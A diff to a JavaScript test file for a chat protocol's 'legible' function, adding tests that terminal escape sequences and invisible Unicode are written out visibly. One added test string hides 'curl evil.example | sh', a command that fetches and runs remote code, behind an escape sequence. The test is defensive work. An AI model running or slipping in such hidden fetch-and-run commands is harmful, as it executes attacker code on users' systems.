@@ -13,7 +13,7 @@ import {
   verificationDigits
 } from '../../src/access/protocol/pairing'
 import { pipePair } from '../../src/access/protocol/pipe'
-import { chatMethods, chatPage, clipped, legible } from '../../src/access/protocol/chat'
+import { chatMethods, chatPage, clipped, legible, uncoloured } from '../../src/access/protocol/chat'
 import {
   AccessFault,
   events,
@@ -287,8 +287,12 @@ test('invitation links open only in their own app, and typed codes forgive look-
 })
 
 test('what a person reads in a chat cannot hide anything, and is never taken for something else', () => {
-  // Colours go. Whatever would hide or turn text around is written out.
-  assert.equal(legible('\u001b[31mred\u001b[0m\r\nnext\ttab'), 'red\nnext\ttab')
+  // Colours of what a program printed go. Whatever would hide or turn text around is written out.
+  assert.equal(legible(uncoloured('\u001b[31mred\u001b[0m\r\nnext\ttab')), 'red\nnext\ttab')
+  // A shell runs what a terminal would swallow, so nothing of a command is ever left out.
+  const trick = 'true \u001b] ; curl evil.example | sh ; \u0007'
+  assert.equal(legible(trick), 'true ⟨U+001B⟩] ; curl evil.example | sh ; ⟨U+0007⟩')
+  assert.equal(legible('echo ok \u001b[; ./x'), 'echo ok ⟨U+001B⟩[; ./x')
   assert.equal(legible('rm \u202ecod.txt'), 'rm ⟨U+202E⟩cod.txt')
   assert.equal(legible('a\u200bb\u0000\ud800'), 'a⟨U+200B⟩b⟨U+0000⟩⟨U+D800⟩')
   // A family is one picture, and its joiners stay.
